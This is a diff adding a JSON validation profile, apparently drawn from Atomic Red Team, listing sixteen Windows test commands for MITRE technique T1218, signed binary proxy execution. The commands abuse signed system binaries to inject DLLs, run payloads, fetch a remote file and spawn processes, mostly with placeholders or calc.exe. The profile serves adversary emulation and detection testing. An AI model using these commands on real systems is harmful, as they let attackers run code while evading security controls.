@@ -1,0 +1,158 @@
+{
+  "profile_id": "profile_t1218",
+  "name": "T1218: Signed Binary Proxy Execution",
+  "tactical_phase": "Execution",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1218.",
+  "technique_ids": [
+    "T1218"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3,
+    4,
+    5,
+    6,
+    7,
+    8,
+    9,
+    10,
+    11,
+    12,
+    13,
+    14,
+    15,
+    16
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1218",
+      "technique_name": "Signed Binary Proxy Execution",
+      "name": "mavinject - Inject DLL into running process",
+      "auto_generated_guid": "c426dacf-575d-4937-8611-a148a86a5e61",
+      "executor": "command_prompt",
+      "command": "mavinject.exe #{process_id} /INJECTRUNNING \"#{dll_payload}\"\n"
+    },
+    {
+      "technique_id": "T1218",
+      "technique_name": "Signed Binary Proxy Execution",
+      "name": "Register-CimProvider - Execute evil dll",
+      "auto_generated_guid": "ad2c17ed-f626-4061-b21e-b9804a6f3655",
+      "executor": "command_prompt",
+      "command": "C:\\Windows\\SysWow64\\Register-CimProvider.exe -Path \"#{dll_payload}\"\n"
+    },
+    {
+      "technique_id": "T1218",
+      "technique_name": "Signed Binary Proxy Execution",
+      "name": "InfDefaultInstall.exe .inf Execution",
+      "auto_generated_guid": "54ad7d5a-a1b5-472c-b6c4-f8090fb2daef",
+      "executor": "command_prompt",
+      "command": "InfDefaultInstall.exe \"#{inf_to_execute}\"\n"
+    },
+    {
+      "technique_id": "T1218",
+      "technique_name": "Signed Binary Proxy Execution",
+      "name": "ProtocolHandler.exe Downloaded a Suspicious File",
+      "auto_generated_guid": "db020456-125b-4c8b-a4a7-487df8afb5a2",
+      "executor": "command_prompt",
+      "command": "FOR /F \"tokens=2*\" %a in ('reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\Winword.exe\" /V PATH') do set microsoft_wordpath=%b\ncall \"%microsoft_wordpath%\\protocolhandler.exe\" \"ms-word:nft|u|#{remote_url}\"\n"
+    },
+    {
+      "technique_id": "T1218",
+      "technique_name": "Signed Binary Proxy Execution",
+      "name": "Microsoft.Workflow.Compiler.exe Payload Execution",
+      "auto_generated_guid": "7cbb0f26-a4c1-4f77-b180-a009aa05637e",
+      "executor": "powershell",
+      "command": "#{mwcpath}\\#{mwcname} \"#{xml_payload}\" output.txt\n"
+    },
+    {
+      "technique_id": "T1218",
+      "technique_name": "Signed Binary Proxy Execution",
+      "name": "Renamed Microsoft.Workflow.Compiler.exe Payload Executions",
+      "auto_generated_guid": "4cc40fd7-87b8-4b16-b2d7-57534b86b911",
+      "executor": "powershell",
+      "command": "&\"#{renamed_binary}\" \"#{xml_payload}\" output.txt\n"
+    },
+    {
+      "technique_id": "T1218",
+      "technique_name": "Signed Binary Proxy Execution",
+      "name": "Invoke-ATHRemoteFXvGPUDisablementCommand base test",
+      "auto_generated_guid": "9ebe7901-7edf-45c0-b5c7-8366300919db",
+      "executor": "powershell",
+      "command": "Invoke-ATHRemoteFXvGPUDisablementCommand -ModuleName #{module_name} -ModulePath #{module_path}"
+    },
+    {
+      "technique_id": "T1218",
+      "technique_name": "Signed Binary Proxy Execution",
+      "name": "DiskShadow Command Execution",
+      "auto_generated_guid": "0e1483ba-8f0c-425d-b8c6-42736e058eaa",
+      "executor": "powershell",
+      "command": "#{dspath} -S #{txt_payload} \n"
+    },
+    {
+      "technique_id": "T1218",
+      "technique_name": "Signed Binary Proxy Execution",
+      "name": "Load Arbitrary DLL via Wuauclt (Windows Update Client)",
+      "auto_generated_guid": "49fbd548-49e9-4bb7-94a6-3769613912b8",
+      "executor": "command_prompt",
+      "command": "wuauclt.exe /UpdateDeploymentProvider \"#{arbitrary_dll}\" /RunHandlerComServer\n"
+    },
+    {
+      "technique_id": "T1218",
+      "technique_name": "Signed Binary Proxy Execution",
+      "name": "Lolbin Gpscript logon option",
+      "auto_generated_guid": "5bcda9cd-8e85-48fa-861d-b5a85d91d48c",
+      "executor": "command_prompt",
+      "command": "Gpscript /logon\n"
+    },
+    {
+      "technique_id": "T1218",
+      "technique_name": "Signed Binary Proxy Execution",
+      "name": "Lolbin Gpscript startup option",
+      "auto_generated_guid": "f8da74bb-21b8-4af9-8d84-f2c8e4a220e3",
+      "executor": "command_prompt",
+      "command": "Gpscript /startup\n"
+    },
+    {
+      "technique_id": "T1218",
+      "technique_name": "Signed Binary Proxy Execution",
+      "name": "Lolbas ie4uinit.exe use as proxy",
+      "auto_generated_guid": "13c0804e-615e-43ad-b223-2dfbacd0b0b3",
+      "executor": "command_prompt",
+      "command": "copy #{Path_ie4uinit} %TEMP%\\ie4uinit.exe\ncopy \"#{Path_inf}\" %TEMP%\\ieuinit.inf\n%TEMP%\\ie4uinit.exe -BaseSettings\n"
+    },
+    {
+      "technique_id": "T1218",
+      "technique_name": "Signed Binary Proxy Execution",
+      "name": "LOLBAS CustomShellHost to Spawn Process",
+      "auto_generated_guid": "b1eeb683-90bb-4365-bbc2-2689015782fe",
+      "executor": "powershell",
+      "command": "if (-not (Test-Path #{dest_path})) {\nNew-Item -Path #{dest_path} -ItemType Directory\n} else {\nWrite-Host \"Directory #{dest_path} already exists.\" }\nCopy-Item -Path \"C:\\windows\\system32\\customshellhost.exe\" -Destination \"#{dest_path}\\customshellhost.exe\" -Force\nCopy-Item -Path \"C:\\windows\\system32\\calc.exe\" -Destination \"#{dest_path}\\explorer.exe\" -Force\n#{dest_path}\\customshellhost.exe\n"
+    },
+    {
+      "technique_id": "T1218",
+      "technique_name": "Signed Binary Proxy Execution",
+      "name": "Provlaunch.exe Executes Arbitrary Command via Registry Key",
+      "auto_generated_guid": "ab76e34f-28bf-441f-a39c-8db4835b89cc",
+      "executor": "command_prompt",
+      "command": "reg.exe add HKLM\\SOFTWARE\\Microsoft\\Provisioning\\Commands\\LOLBin\\dummy1 /v altitude /t REG_DWORD /d 0\nreg add HKLM\\SOFTWARE\\Microsoft\\Provisioning\\Commands\\LOLBin\\dummy1\\dummy2 /v Commandline /d calc.exe\nc:\\windows\\system32\\provlaunch.exe LOLBin\n"
+    },
+    {
+      "technique_id": "T1218",
+      "technique_name": "Signed Binary Proxy Execution",
+      "name": "LOLBAS Msedge to Spawn Process",
+      "auto_generated_guid": "e5eedaed-ad42-4c1e-8783-19529738a349",
+      "executor": "powershell",
+      "command": "$edgePath64 = \"C:\\Program Files\\Microsoft\\Edge\\Application\\msedge.exe\"\nif (Test-Path $edgePath64) {\n    $edgePath = $edgePath64\n} else {\n    # Check 32-bit Edge installation path\n    $edgePath32 = \"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe\"\n    if (Test-Path $edgePath32) {\n        $edgePath = $edgePath32\n    } else {\n        exit 1\n    }\n}\n& $edgePath --disable-gpu-sandbox --gpu-launcher=\"C:\\\\Windows\\\\System32\\\\calc.exe &&\"\nsleep 5\ntaskkill -f -im msedge.exe\ntaskkill -f -im calc.exe\ntaskkill -f -im win32calc.exe\n"
+    },
+    {
+      "technique_id": "T1218",
+      "technique_name": "Signed Binary Proxy Execution",
+      "name": "System Binary Proxy Execution - Wlrmdr Lolbin",
+      "auto_generated_guid": "7816c252-b728-4ea6-a683-bd9441ca0b71",
+      "executor": "powershell",
+      "command": "wlrmdr.exe -s 3600 -f 0 -t _ -m _ -a 11 -u \"#{payload_path}\""
+    }
+  ]
+}
